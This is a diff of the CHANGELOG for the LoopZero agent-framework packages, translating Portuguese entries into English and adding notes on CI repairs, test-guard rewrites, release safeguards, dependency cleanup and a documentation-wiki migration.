+  `pg` and `@types/pg` went into `ignoreDependencies` for the same kind of reason: the only consumer is a test, and the Knip config ignores `**/tests/**` by design.
+
+### Fixed
+- **Two CI jobs failed because nothing was built before them.** `Lint + Format` ran `pnpm install` and went straight to `pnpm lint`. ESLint's type-aware rules resolve `loopzero-agents` through the package's `types` field, which points to `dist/`; on a fresh checkout that directory does not exist, **every type that crosses the package boundary becomes `error`**, and the rules report `acts as 'any'` pointing at application code that has no defect at all. `Playwright Postgres templates` built only `loopzero`, whose dts step imports `loopzero-agents`: `TS2307 Cannot find module`.
+
+  It passed locally because `dist/` is left over from a previous build; in other words, **the local gate had been giving false confidence** for the whole time these jobs were red. Causality proven, not inferred: removing `packages/agents/dist` locally brings up exactly the CI errors, and restoring the directory makes the lint exit 0 again.
+
+### Fixed
+- **`Postgres Jobs CI` runs again, and the 6 `SKIP LOCKED` assertions executed for the first time (backlog B-M67-09, #207).** The workflow had been red since at least 2026-08-10, on `main` **and** `develop`, 8 consecutive runs. The cause was `Cannot find package 'pg'`: the six tests ended up `skipped` and the job exited 1. The race-safety test for concurrent dequeue (the only place where `SKIP LOCKED` semantics are checked against a real Postgres, since the local `pg-mem` covers SQL shape and not concurrency) **never actually ran**.
+
+  `pg` was not declared in any workspace manifest. The comment at the top of the test claimed the dynamic import *"keeps the test loadable even when pg isn't installed … resolved from `packages/loopzero` node_modules in CI"*; both halves were false: `beforeAll` blows up as soon as the suite runs (and it does run, because the only guard was `skipIf(!POSTGRES_URL)` and CI sets the variable), and `packages/loopzero` did not declare `pg` either.
+
+  Besides declaring the dependency, the guard now tells the truth: with `POSTGRES_URL` set, a missing `pg` is a **failure**, not a skip. Skipping would leave the job **green without a single assertion having run**, which is worse than the red it replaces, because a green gate is a gate nobody rereads. There is now a single failure and it names the cause in one sentence, instead of an `ERR_MODULE_NOT_FOUND` taking down the file.
+
+  Checked against a real Postgres (`postgres:15-alpine` in a container, torn down in the same run): **7 green**. That they would pass was not guaranteed: they had never run.
+
+### Fixed
+- **The back-merge workflow now merges instead of opening a PR.** The first version opened a `main → workspace` PR, on the reasoning that a merge can conflict and a workflow that resolves conflicts unsupervised rewrites someone's work without asking. The reasoning still holds; the mechanism does not: the repository has *"Allow GitHub Actions to create and approve pull requests"* turned off (`can_approve_pull_request_reviews: false`), and the first run failed with `GitHub Actions is not permitted to create or approve pull requests`. A workflow that is red by default protects nothing; it trains the team to ignore red.
+
+  The conflict concern is now honored by the merge itself: the job merges **only** when git can do it without conflict, and never resolves one. A conflict fails the job loudly, which is a legitimate red (something genuinely needs a human) and not red-by-default. Going back to the PR form is a one-line change, on the day that setting is turned on.
+
+### Added
+- **Two halves of a release gate that almost let an artifact through under an already-published version (backlog B-M67-07).** In M67, `pnpm version-packages` computed `loopzero-agents@7.5.0`, a version npm had had for two days, with different content. The cause was a stale base: the release commit landed on `main`, `workspace` never got the back-merge, so the already-consumed changesets were still on disk and the bump was recomputed.
+
+  `scripts/verify-version-not-published.mjs` runs inside `pnpm version-packages`, after the versions are written and before any tag or publish, and refuses loudly when the registry already has the computed version. It checks **only** the packages whose `version` differs from `HEAD`: sweeping the whole workspace flags untouched packages, which are naturally at the version they last published. The decision is pure, with the registry lookup injected, and tested against the literal M67 case.
+
+  Why not trust npm to refuse: `changeset publish` **skips** a version it finds in the registry. The release reports success while publishing nothing, and the local CHANGELOG and tag keep claiming a number whose content is not what went live. The silent mode is the danger.
+
+  `.github/workflows/release-backmerge.yml` closes the other half: on every push to `main`, it opens a `main → workspace` PR when `workspace` is behind. The target is `workspace` and not `develop` because `develop` integrates and never originates (`git-safety.md` § 1); a PR and not a push because a merge can conflict, and a workflow that resolves conflicts unsupervised rewrites other people's work without asking.
+
+### Fixed
+- **The last two reds of B-M67-01, which had a product decision behind them (items 7 and 8).** The in-process↔HTTP parity test mocked `'loopzero-agents'` (the public barrel) while the SUT imports from `./bridge/agent-endpoint.js`, a relative path: the double never intercepted anything and the real `compileAgentModule` refused the synthetic module. Repointed, with an anti-vacuity floor that counts the double's calls; without it, the next refactor of the path goes back to exercising the real code silently.
+
+  The other one claimed the stream reader should **end cleanly** on an error chunk. loopzero#136 decided the opposite and the implementation followed (`read-message-stream.ts`: *"thrown, never swallowed"*). Ending cleanly would leave the consumer with a truncated turn and no sign that it failed, the silent mode `.claude/rules/error-handling.md` forbids. The test was aligned with the current contract (a typed refusal, with the message the server reported) while keeping what it always protected: the partial text produced **before** the error has already reached the consumer. Failing loudly cannot mean swallowing what was already true.
+
+- **The pnpm 11 gate no longer fails without saying why.** It swallowed the `pnpm install` stderr (`catch {}`) and failed with an `expected false to be true` with no diagnosis. The real cause is neither pnpm nor the `onlyBuiltDependencies` hint it guards: between `changeset version` and `changeset publish`, the template pins workspace versions the registry does not have yet, and every scaffold becomes uninstallable. The red stays (it is honest) but it now names the unpublished pins and says the cause is the publish window.
+
+### Fixed
+- **Four guards guard again (backlog B-M67-01, items 9-15).** All of them red by default for several milestones, each for a different mechanical cause and none of them a product defect:
+
+  - **The harness invariant guard read a file that no longer exists.** M49 (`bb1f4a51`) deleted the inline translator and replaced it with `present-ui-message-stream.ts`; the list was not repointed. The effect is worse than "one red test": the `ENOENT` took down the whole file, so the **other five** harness files stopped being checked along with it (a test that blows up does not report what would have passed). Repointed, and with an existence assertion that fails saying "the list is stale" instead of `ENOENT`.
+  - **The clean-break gate flagged a symbol nobody reintroduced.** `messagesToAgentEvents`, from the TUI's ai-free path, matched the `AgentEvent` pattern because it contains the substring. Bounded by `\b`.
+  - **The fixtures index pointed to `onda1-hello-loopzero`;** the directory has been called `wave1-hello-loopzero` since the translation. One orphan row and one directory without a row, for the same reason.
+  - **The task-marker guard flagged itself, sideways.** `no-ptbr.test.ts` explains, in a comment, that it exempts `task-marker.test.ts` because of "an English `TODO:` marker", and the explanation **is** a marker in a comment. The exemption is now reciprocal, because the reason is: a gate whose prose explains what it looks for cannot be what it looks for.
+  - **`ls-lint` took 112 s and blew the 30 s timeout.** The cause was not `ls-lint`: `.ls-lint.yml` declares only `packages/loopzero/src`, but the walker descends the whole tree before filtering, and the cycle's read-only study zones held **74,502 third-party files**. The test was green when nobody was researching and red when someone was, the worst kind of flakiness. Zones added to `ignore`: **2,59 s → 0,05 s** measured.
+
+### Fixed
+- **`loopzero-agents` stopped declaring `loopzero-sdk-tools` and `loopzero-sdk-pty` in two places with different ranges (backlog B-M67-01, item 6).** Both lived in `dependencies` **and** in `devDependencies`: `sdk-pty` as `>=0.2.0 <1.0.0` in one bucket and `^0.2.0` in the other. The suite ran against one version and the consumer installed another; it is the same failure mode ADR 0062 documented in the presenter. The `devDependencies` entries were removed: the correct bucket is `dependencies`, because `loopzero-agents/tools` re-exports `loopzero-sdk-tools` **statically**, so a missing copy would break the subpath on import, not degrade it.
+
+  In the same manifest, `peerDependenciesMeta` marked both as optional peers without a matching `peerDependencies` entry. Orphan metadata: the npm client only reads it to qualify a declared peer, so the published manifest claimed an optionality that never existed. Removed, and now guarded: every `peerDependenciesMeta` key needs a matching peer.
+
+  The guard that should have caught this (`test_sdk_tools_peer_is_closed_caret`) required the literal `peerDependencies['loopzero-sdk-tools'] === '^0.11.0'`, had been red by default since the bucket change, and the line moved 15 minors underneath it. It now asserts the property: no open SDK-family range (in `dependencies` too, not only in peers), one bucket per manifest, a coherent `peerDependenciesMeta`.
+
+### Fixed
+- **The `loopzero-ui` peer guards no longer require a line that was discontinued on purpose (backlog B-M67-01, items 1-4).** They pinned the literals `0.14.x` / `0.18.x` / `0.19.0` / `^1.0.0`. Commit `f09fbbac` narrowed the peer to `^1.1.0` and dropped the 0.x clauses deliberately, in the AI-exclusive pivot, and the four tests went red **by default**. A permanently red guard protects nothing: it trains the team to ignore red. They now assert **coherence with the canonical template** (the peer floor cannot sit above the floor the template pins), which is the property they always meant to express, and they need no edit when the line legitimately moves forward.
+
+  The rewrite exposed a real defect the literal was hiding: the template pinned `loopzero-ui@^1.0.0` while the peer required `^1.1.0`. With `latest` at 1.3.2 the install passes; with a lockfile resolving the template floor, `npm install` breaks with ERESOLVE, exactly the failure mode V3-2 created the guard to catch. The template now pins `^1.1.0`.
+
+  The range membership check was also wrong: it approximated caret as "shares the major", so `^1.1.0` "accepted" `1.0.0`. The first version of the fix went **green for the wrong reason** because of that. The helper now implements npm's caret semantics (inclusive floor, window up to the next major; for `0.x`, the caret pins the minor) and has its own negative lens: six forms that are not caret must be refused.
+
+### Fixed
+- **The symbol-fabrication detector queried the registry with the whole specifier.** For a scoped import with a subpath (`loopzero-sdk/errors`) it asked npm for `loopzero-sdk/errors`, which answers **HTTP 405**, read as "ambiguous" and reported as `symbol_fab_unverifiable`. The `loopzero-agents` barrel alone has 8 imports of that form, and the noise was enough to cap `/plan-confidence` at 70 on a plan with no import problem at all. The correct name was already computed one line above.
+- **The same detector did not skip `virtual:` specifiers.** Vite/Rollup virtual modules are resolved by a plugin at build time and never published; querying them in the registry can only return "does not exist". The prefix belongs next to `node:`, which was already skipped for the same reason. ADRs **0033, 0034 and 0035** waived this same finding three times, and all three named this fix as the durable one before deferring it.
+- **The `template-default` fixture guard no longer freezes a major.** It required `^2.x` of the SDK while the canonical template the fixture mirrors already pinned `^4.50.0`: both sides stale, in opposite directions. Moving the literal from `^2.` to `^4.` would only push the rot one step; the guard now asserts **coherence between fixture and template**, which is the property it always meant to express.
 - **The publish guard no longer blocks a release with a false accusation (#200).** `check-pack-no-workspace` decided which tarball `pnpm pack` had written by reading the last line of its stdout. Locally that line is the filename; in CI the reporter prints a JSON block whose last line is `}`, so the guard looked for a file called `}`, `tar` could not open it, and the failure was reported — correctly, by its own design — as an UNKNOWN rather than as clean. Every package then failed and the release aborted claiming 6 uninstallable manifests. Nothing was wrong with any manifest: the fault was in the oracle. It now diffs the pack destination, which has no output format to break, and throws on zero or many instead of guessing a name.
 
 ### Fixed
@@ -5698,53 +5698,53 @@ deve passar a ler `code`.
 - `loopzero-agents` public type names are English: `ToolComNome` -> `NamedTool`, `ListOptionsSemPaginacao` -> `ListOptionsWithoutPagination`, `AgentComListaEstreitada` -> `AgentWithNarrowedList`. The old names remain as deprecated aliases and will be removed in the next major. Reported from a consumer (LoopCode B-053): it enforces English-only in its own source, and that rule cannot hold at the boundary — writing `const o: ListOptionsSemPaginacao = …` reintroduces Portuguese into an English file through a name the consumer does not own.
 
 ### Added
-- **`ROADMAP-v3.md` — absorver o que o consumidor ainda reconstrói (M67–M86).** A iniciativa nasce de uma medição, não de uma intuição: uma cross-validation entre o LoopZero e o **LoopCode** — um produto real construído sobre `loopzero-agents`, com 71 sites de import — inventariou linha a linha o que o LoopCode ainda teve que escrever sozinho. São ≈ 6.900 LOC de mecanismo sem nenhuma política de produto dentro: motor de hooks, GC de transcript, ciclo de vida de sessão, config em camadas, canal de pergunta ao humano, fila de aprovação, árvore de instruções, roteador de comandos, doctor. Cada milestone absorve *mecanismo* e deixa *vocabulário* no produto — a mesma forma que fez `foldTurnLifecycle`, `Toolset` e `ApprovalPosture` funcionarem, e que já deletou código do consumidor oito vezes. M67 (fronteira em camadas) e M68 (o `settingSources` do repositório exige evidência de confiança, hoje um vetor de execução de comando arbitrário quando o cwd é um repo que o usuário acabou de clonar) vêm primeiro; M86 fecha o laço migrando o LoopCode e publicando o ledger de deleção. Numeração global contínua com v1/v2 — próximo livre era M67. Evidência em `cross-validation-output/`. (crossval-loopcode-2026-08-12)
+- **`ROADMAP-v3.md`: absorb what the consumer still rebuilds (M67-M86).** The initiative comes from a measurement, not a hunch: a cross-validation between LoopZero and **LoopCode** (a real product built on `loopzero-agents`, with 71 import sites) inventoried line by line what LoopCode still had to write on its own. That is ≈ 6,900 LOC of mechanism with no product policy inside: hook engine, transcript GC, session lifecycle, layered config, ask-the-human channel, approval queue, instruction tree, command router, doctor. Each milestone absorbs *mechanism* and leaves *vocabulary* in the product, the same shape that made `foldTurnLifecycle`, `Toolset` and `ApprovalPosture` work, and that has already deleted consumer code eight times. M67 (layered boundary) and M68 (the repository's `settingSources` requires trust evidence; today it is an arbitrary command execution vector when the cwd is a repo the user just cloned) come first; M86 closes the loop by migrating LoopCode and publishing the deletion ledger. Global numbering continues from v1/v2; the next free one was M67. Evidence in `cross-validation-output/`. (crossval-loopcode-2026-08-12)
 - **Peer study of NVIDIA's NOOA, and the four gaps it actually exposes** (`.claude/knowledge-base/discoveries/blueprints/nooa-peer-study-sota-gap-blueprint.md`). `NVIDIA-NeMo/labs-OO-Agents` (Apache-2.0, arXiv 2607.20709) is the first peer shipping agent-as-a-Python-object with a published evaluation. Read over the network; **not cloned** into the study zone and nothing copied. The comparison came out narrower than their README suggests — we lead on interception (8 hook points vs 3), isolation (injected vetted sandbox + mandatory permission gate vs an AST deny-list their own source calls "not a security boundary"), shipped guardrail detectors (5 vs 0) and the entire product surface. What survives as a real gap is one thing we can't argue our way out of: they submitted their system to public benchmarks and we never have. The blueprint orders that first, ahead of the feature work.
 
 - **An English-only gate over loopzero source (`tests/lint/no-ptbr.test.ts`).** The rename of the public type names (above) fixed the boundary; nothing stopped the next Portuguese identifier from landing behind it. The gate fails the suite on Portuguese in source — identifiers included — so the property holds by construction instead of by review attention. It ships with the last offender already removed: the final Portuguese identifier in `packages/agents/src/auth/auth-provider.ts`. Same driver as the rename — a consumer (LoopCode B-053) that enforces English-only in its own source and cannot have that rule broken through names it does not own.
 
-- **A documentação e o rastro de decisão agora são uma wiki só, em `wiki/`.** As duas árvores separadas — `docs/` (produto e arquitetura) e `knowledge-base/` (grill → blueprint → plan → review → ADR → milestone) — viraram um bundle [Open Knowledge Format](https://github.com/GoogleCloudPlatform/knowledge-catalog/blob/main/okf/SPEC.md) v0.2 com 73 conceitos. Cada conceito declara um `type`, diz de onde veio (`sources`) e quem o escreveu (`generated`), e aponta para os conceitos com que se relaciona — então uma afirmação de produto se liga ao trabalho que a produziu sem que ninguém precise saber em qual das duas pastas procurar. O grafo passa no gate de produtor (`okf-validate --strict`): zero link quebrado, zero conceito órfão. Começa em `wiki/index.md`. (wiki-okf-2026-08)
-- Glossário em `wiki/glossary.md`: o vocabulário que a wiki usava sem definir, dos dois lados — o da superfície de agente (waist, capability, LoopStrategy, run-context, zero-behavior proof) e o do rastro de decisão (grill, blueprint, ADR, milestone run, out-of-scope cross-check). (wiki-okf-2026-08)
+- **The documentation and the decision trail are now a single wiki, in `wiki/`.** The two separate trees, `docs/` (product and architecture) and `knowledge-base/` (grill → blueprint → plan → review → ADR → milestone), became an [Open Knowledge Format](https://github.com/GoogleCloudPlatform/knowledge-catalog/blob/main/okf/SPEC.md) v0.2 bundle with 73 concepts. Each concept declares a `type`, says where it came from (`sources`) and who wrote it (`generated`), and points to the concepts it relates to, so a product claim links to the work that produced it without anyone having to know which of the two folders to search. The graph passes the producer gate (`okf-validate --strict`): zero broken links, zero orphan concepts. It starts at `wiki/index.md`. (wiki-okf-2026-08)
+- Glossary in `wiki/glossary.md`: the vocabulary the wiki used without defining, on both sides: the agent surface (waist, capability, LoopStrategy, run-context, zero-behavior proof) and the decision trail (grill, blueprint, ADR, milestone run, out-of-scope cross-check). (wiki-okf-2026-08)
 
 ### Removed
-- **`docs/` e `knowledge-base/` foram removidas.** Todo o conteúdo autoral das duas — 71 documentos — está em `wiki/`, com o corpo preservado; a wiki é agora a única cópia. Os 15 registros `phase-0-typecheck-pre-flight-*.md` eram saída de teste, não conhecimento autoral: viraram um conceito só (`wiki/gates/typecheck-pre-flight.md`) que carrega todas as execuções numa tabela, e o teste passou a escrevê-los em `.audit/typecheck/` (gitignored) — um arquivo gerado, sem frontmatter, quebraria a única regra dura do bundle. (wiki-okf-2026-08)
-- **`knowledge-base/references/` (166 MB de clone do peer `sst/opencode`) foi removida e NÃO foi migrada.** Material de estudo de terceiro não entra no repo: copiá-lo traria a licença dele junto, o que `.claude/rules/reference-provenance.md` proíbe. O que sobrevive é a nossa metadata curada, em `wiki/references-catalog.md` — que preserva a URL do repo e o comando de clone, então voltar a estudá-lo é re-clonar. (wiki-okf-2026-08)
+- **`docs/` and `knowledge-base/` were removed.** All authored content from both (71 documents) is in `wiki/`, with the body preserved; the wiki is now the only copy. The 15 `phase-0-typecheck-pre-flight-*.md` records were test output, not authored knowledge: they became a single concept (`wiki/gates/typecheck-pre-flight.md`) that carries every run in a table, and the test now writes them to `.audit/typecheck/` (gitignored). A generated file without frontmatter would break the bundle's only hard rule. (wiki-okf-2026-08)
+- **`knowledge-base/references/` (166 MB clone of the peer `sst/opencode`) was removed and NOT migrated.** Third-party study material does not go into the repo: copying it would bring its license along, which `.claude/rules/reference-provenance.md` forbids. What survives is our curated metadata, in `wiki/references-catalog.md`, which keeps the repo URL and the clone command, so studying it again means re-cloning. (wiki-okf-2026-08)
 
 ### Changed
-- Os dois testes que liam documentos do disco foram repontados para a wiki: `tests/unit/migration-guide-clean-break.test.ts` lê o guia de migração em `wiki/migration/`, e `tests/integration/typecheck-clean-gate.test.ts` grava seu registro em `.audit/typecheck/`. Sem isso a remoção de `docs/` deixaria a suíte vermelha. (wiki-okf-2026-08)
-- A linha de `loopzero-plugins` na tabela de ecossistema passa a descrever os 11 pacotes que realmente existem no repo irmão; a afirmação anterior de "1 pacote publicado (`plugin-cors`)" era falsa — esse pacote não existe. (docs-reorg-2026-08)
-- Documentação realinhada ao layout de repositórios de 2026-08: a tabela de ecossistema do `CLAUDE.md` passa a citar os caminhos reais dos projetos irmãos (`../loopzero-ui/`, `../../loopzero-platform/loopzero/`), os links de ADR resolvem em `.claude/knowledge-base/adrs/` (o antigo `docs/adr/` não existe) e toda referência a documento inexistente é marcada como ausente em vez de linkada. (docs-reorg-2026-08)
-- **O merge de duas fontes do `agents.bridge` acabou (#140).** A bridge consome UMA timeline ordenada (`run.events()` do SDK) em vez de fundir `onDelta` com um `run.stream()` pós-conclusão. Some o aparelho inteiro — fila assíncrona, sink de delta, `mergeDeltaStream`, `MergeState` — e com ele a dedup **por comparação de conteúdo**, que era de onde saíam o #47 (ordem), o #138 (namespace de `callId`) e o fallback de timestamp. `sdk-adapter-merge.ts` (221 linhas) foi deletado; `sdk-timeline.ts` (137) o substitui.
-- **O que sobreviveu, e por quê.** Uma dedup de tool keyed por `callId`+`modelCallId`, porque nenhuma das duas fontes é completa: só o delta carrega `modelCallId`, e só a mensagem reporta um erro de tool que o delta apenas abriu. Preferir uma delas perde os casos da outra em silêncio. Isso é dedup por **id** — o que o produtor atribuiu —, não por texto, que era o palpite.
+- The two tests that read documents from disk were repointed to the wiki: `tests/unit/migration-guide-clean-break.test.ts` reads the migration guide in `wiki/migration/`, and `tests/integration/typecheck-clean-gate.test.ts` writes its record to `.audit/typecheck/`. Without this, removing `docs/` would turn the suite red. (wiki-okf-2026-08)
+- The `loopzero-plugins` row in the ecosystem table now describes the 11 packages that actually exist in the sibling repo; the previous claim of "1 published package (`plugin-cors`)" was false, since that package does not exist. (docs-reorg-2026-08)
+- Documentation realigned with the 2026-08 repository layout: the `CLAUDE.md` ecosystem table now cites the real paths of the sibling projects (`../loopzero-ui/`, `../../loopzero-platform/loopzero/`), ADR links resolve to `.claude/knowledge-base/adrs/` (the old `docs/adr/` does not exist) and every reference to a missing document is marked as absent instead of linked. (docs-reorg-2026-08)
+- **The two-source merge in `agents.bridge` is gone (#140).** The bridge consumes ONE ordered timeline (the SDK's `run.events()`) instead of merging `onDelta` with a post-completion `run.stream()`. The whole apparatus goes away (async queue, delta sink, `mergeDeltaStream`, `MergeState`) and with it the dedup **by content comparison**, which is where #47 (ordering), #138 (`callId` namespace) and the timestamp fallback came from. `sdk-adapter-merge.ts` (221 lines) was deleted; `sdk-timeline.ts` (137) replaces it.
+- **What survived, and why.** A tool dedup keyed by `callId`+`modelCallId`, because neither source is complete: only the delta carries `modelCallId`, and only the message reports a tool error that the delta merely opened. Preferring one of them silently loses the other's cases. This is dedup by **id** (what the producer assigned), not by text, which was the guess.
 
 ### Fixed
-- O template do `create-loopzero` mandava o usuário instalar a UI a partir de `../loopzero-ui`, diretório que não existe mais — o repo/pacote é `loopzero-ui`. Quem seguisse o passo a passo do `SKILL.md` gerado batia em "no such file or directory" no `npm pack`. (docs-reorg-2026-08)
-- O gate `check_xrefs.py` deixa de reprovar por um falso positivo. A regex `cycle-([a-z]+)` não exigia fronteira à esquerda, então o nome da skill `middleware-lifecycle-engineer` casava o trecho "life**cycle-engineer**" e o gate exigia um `rules/cycle-engineer.md` que nunca foi referenciado por ninguém. Com a fronteira, o repo volta a `Overall: PASS`. (docs-reorg-2026-08)
-- `pnpm loopzero-ui:link` volta a funcionar. O guard do script, o `pnpm-workspace.linked-ui.yaml` e os testes procuravam o irmão em `../loopzero-ui`, diretório renomeado para `../loopzero-ui` — o comando falhava com "sibling checkout not found" em qualquer máquina com o layout atual. (docs-reorg-2026-08)
-- **O gate que protege o `abort()` deixa de reprovar por acaso (#165).** O teste esperava um número fixo de macrotasks para o delta chegar ao store; sob a suíte completa reprovava cerca de uma execução em três — e reprovava **na precondição**, então o comportamento que ele existe para provar nunca era exercido. A contagem não era uma margem apertada, era o eixo errado: medido, o loop precisa de **1** macrotask com a máquina ociosa, mas a fila de timers drena independente de quando a cadeia de promises do stream recebe sua vez. A espera agora é por condição observável, não por contagem.
+- The `create-loopzero` template told the user to install the UI from `../loopzero-ui`, a directory that no longer exists; the repo/package is `loopzero-ui`. Anyone following the generated `SKILL.md` step by step hit "no such file or directory" on `npm pack`. (docs-reorg-2026-08)
+- The `check_xrefs.py` gate no longer fails on a false positive. The regex `cycle-([a-z]+)` did not require a left boundary, so the skill name `middleware-lifecycle-engineer` matched the substring "life**cycle-engineer**" and the gate required a `rules/cycle-engineer.md` that nobody ever referenced. With the boundary, the repo is back to `Overall: PASS`. (docs-reorg-2026-08)
+- `pnpm loopzero-ui:link` works again. The script's guard, `pnpm-workspace.linked-ui.yaml` and the tests looked for the sibling at `../loopzero-ui`, a directory renamed to `../loopzero-ui`; the command failed with "sibling checkout not found" on any machine with the current layout. (docs-reorg-2026-08)
+- **The gate that protects `abort()` no longer fails by chance (#165).** The test waited a fixed number of macrotasks for the delta to reach the store; under the full suite it failed about one run in three, and it failed **at the precondition**, so the behavior it exists to prove was never exercised. The count was not a tight margin, it was the wrong axis: measured, the loop needs **1** macrotask on an idle machine, but the timer queue drains regardless of when the stream's promise chain gets its turn. The wait is now on an observable condition, not a count.
 
 ## [loopzero-agents@7.2.0] - 2026-08-05
 
 ### Fixed
-- **O canal de diagnóstico do #173 agora funciona de verdade — antes ele resolvia e não entregava.** O reexport shipado no #173 instalava o sink num registro diferente daquele em que o SDK escreve, sempre que a árvore tinha duas cópias do `loopzero-sdk` (o que acontece quando dois dependentes resolvem conjuntos de peers diferentes — medido nesta árvore). O símbolo existia, a função era chamável, nada lançava, e nenhum diagnóstico chegava. Corrigido no `loopzero-sdk@4.39.2`, que passa a guardar o registro num slot compartilhado por todas as cópias do processo; este bump é o que traz a correção. Provado com as duas cópias vivas: o sink instalado via `loopzero-agents` recebe o que a outra cópia emite.
+- **The #173 diagnostics channel now actually works. Before, it resolved and delivered nothing.** The reexport shipped in #173 installed the sink in a different registry from the one the SDK writes to, whenever the tree had two copies of `loopzero-sdk` (which happens when two dependents resolve different peer sets, measured in this tree). The symbol existed, the function was callable, nothing threw, and no diagnostic arrived. Fixed in `loopzero-sdk@4.39.2`, which now keeps the registry in a slot shared by every copy in the process; this bump is what brings the fix. Proven with both copies alive: the sink installed via `loopzero-agents` receives what the other copy emits.
 
 ### Added
-- **`loopzero-agents` reexporta `setDiagnosticsSink` e o tipo `DiagnosticsSink` (#173).** Um consumidor cuja fronteira de camadas proíbe importar `loopzero-sdk` diretamente não tinha como instalar um sink: o canal existia e era inalcançável de dentro da fronteira. Reexport puro, sem semântica nova — o silêncio-por-padrão do SDK continua sendo a postura certa para uma biblioteca, e **onde** escrever segue sendo decisão do consumidor. O custo da lacuna foi medido antes de ser fechado: em loopzero-sdk#165 um 429 foi investigado pela hipótese errada porque a retentativa era invisível, e a correção do SDK que a tornou visível não alcançava quem respeitava a fronteira.
+- **`loopzero-agents` reexports `setDiagnosticsSink` and the `DiagnosticsSink` type (#173).** A consumer whose layer boundary forbids importing `loopzero-sdk` directly had no way to install a sink: the channel existed and was unreachable from inside the boundary. Pure reexport, no new semantics: the SDK's silent-by-default stance is still the right one for a library, and **where** to write is still the consumer's decision. The cost of the gap was measured before it was closed: in loopzero-sdk#165 a 429 was investigated under the wrong hypothesis because the retry was invisible, and the SDK fix that made it visible did not reach anyone who respected the boundary.
 
 ## [loopzero-presenter@0.4.0 + loopzero-agents@7.1.0 + loopzero@0.45.0] - 2026-08-05
 
 ### Changed
-- **O ai-sdk sai da superfície publicada: instalar `loopzero` não traz mais o pacote `ai`.** O LoopZero passa a ser dono do wire `UIMessageStream` — schema, parser e reconstrutor próprios em `loopzero-presenter/wire`. **O formato da frame não muda**: um cliente ai-sdk continua conversando com um servidor LoopZero, e nenhum app existente precisa de migração. Antes, `ai` era peer obrigatório na prática porque o consumidor do stream o importava em runtime.
-- **BREAKING (interno): `ai` deixa de ser `peerDependency` de `loopzero` e `loopzero-agents`.** Apps que o declaravam só por causa do LoopZero podem removê-lo. Quem usa `@ai-sdk/react`/`useChat` diretamente continua instalando por conta própria — e continua funcionando, porque o wire é o mesmo.
-- **O template do `create-loopzero` não fixa mais `ai`.** Um app novo instala zero pacotes ai-sdk.
+- **The ai-sdk leaves the published surface: installing `loopzero` no longer brings the `ai` package.** LoopZero now owns the `UIMessageStream` wire, with its own schema, parser and rebuilder in `loopzero-presenter/wire`. **The frame format does not change**: an ai-sdk client still talks to a LoopZero server, and no existing app needs a migration. Before, `ai` was a required peer in practice because the stream consumer imported it at runtime.
+- **BREAKING (internal): `ai` is no longer a `peerDependency` of `loopzero` and `loopzero-agents`.** Apps that declared it only because of LoopZero can remove it. Anyone using `@ai-sdk/react`/`useChat` directly still installs it themselves, and it still works, because the wire is the same.
+- **The `create-loopzero` template no longer pins `ai`.** A new app installs zero ai-sdk packages.
 
 ### Fixed
-- **Um erro de provider no meio do stream não descarta mais o texto já entregue.** O tratamento de erro do wire preserva o turno parcial e só então falha — antes, a forma como a falha era propagada podia levar junto o conteúdo que o usuário já tinha visto.
-- **Frames com terminador CRLF passam a ser lidos.** O SSE admite CRLF, LF e CR; um proxy que reescreve o terminador produzia silêncio total — nenhum erro, nenhuma renderização. Agora os três são normalizados.
-- **O frame terminal `[DONE]` deixa de ser um risco.** Ele não é JSON, e qualquer parser que o tratasse como tal quebraria no último frame de toda resposta.
+- **A provider error mid-stream no longer discards text already delivered.** The wire's error handling keeps the partial turn and only then fails. Before, the way the failure was propagated could take along content the user had already seen.
+- **Frames with a CRLF terminator are now read.** SSE allows CRLF, LF and CR; a proxy that rewrote the terminator produced total silence: no error, no rendering. All three are now normalized.
+- **The terminal `[DONE]` frame is no longer a risk.** It is not JSON, and any parser that treated it as such would break on the last frame of every response.
 
 ### Added
-- **Dois gates novos:** `pnpm check:ai-free` prova que nenhum pacote publicável carrega `ai` (falha se o `dist/` não existir — sem artefato ele não mede nada); `pnpm check:wire-parity` avisa quando o ai-sdk ganha uma variante de frame que o nosso espelho não modela. O `ai` permanece como `devDependency` para servir de **oráculo**: um teste diferencial alimenta o mesmo stream nos dois parsers e exige saída idêntica, variante por variante.
+- **Two new gates:** `pnpm check:ai-free` proves that no publishable package carries `ai` (it fails if `dist/` does not exist, since without an artifact it measures nothing); `pnpm check:wire-parity` warns when the ai-sdk gains a frame variant our mirror does not model. `ai` stays as a `devDependency` to serve as an **oracle**: a differential test feeds the same stream into both parsers and requires identical output, variant by variant.
 
 ## [loopzero-agents@7.0.0 + loopzero@0.44.3] - 2026-08-05
 
@@ -5757,9 +5757,9 @@ deve passar a ler `code`.
 - **Pre-publish guard against the `workspace:` protocol (#153).** CI packs every publishable package and fails if a tarball still carries `workspace:` — the defect that made `loopzero` 0.19.0–0.30.0 uninstallable. Those versions are now deprecated on npm.
 
 ### Changed
-- **BREAKING: dois re-exports do `loopzero-agents` mudam de nome, acompanhando o `loopzero-sdk@4.39.0`.** `sessaoTemEscritor` vira `sessionHasWriter` (em `loopzero-agents/persistence`) e `detectBwrapMemoizado` vira `detectBwrapMemoized` (em `loopzero-agents/sandbox`). Os dois nomes eram portugueses e atravessavam a camada verbatim; o SDK os traduziu ao tornar seu código inglês-only, e a camada não guarda alias — um alias manteria o identificador português vivo na superfície publicada, que é justamente o que a mudança existe para remover. Quem importa qualquer um dos dois renomeia na chamada; nada mais muda.
-- **`loopzero-sdk` sobe de 4.27.0 para 4.39.0 e traz doze correções pedidas daqui.** Entre elas: `run.stream()` deixa de terminar em silêncio quando o run falha (#101), o extended thinking para de colar a assinatura de um round no texto do round seguinte (#122), `Agent.describe()` passa a reportar os subagents que o runtime de fato resolve (#123), `mcpLifecycle: 'session'` finalmente mantém o servidor MCP vivo entre turnos (#155) e as embeddings de `azure-openai`, `cohere` e `gemini` passam a funcionar (#128, #159). O gate de compatibilidade (`SUPPORTED_SDK_RANGE`) já admitia a faixa, então nenhum app precisa mexer em config.
-- **BREAKING (comportamento): as diagnostics do SDK agora são silenciosas por padrão (loopzero#147).** Sem um sink instalado, a biblioteca não escreve mais nada no terminal — antes ela ia direto para o stderr e corrompia o frame de qualquer TUI. Quem lia avisos do SDK pelo stderr restaura em uma linha: `setDiagnosticsSink((m) => process.stderr.write(m))`.
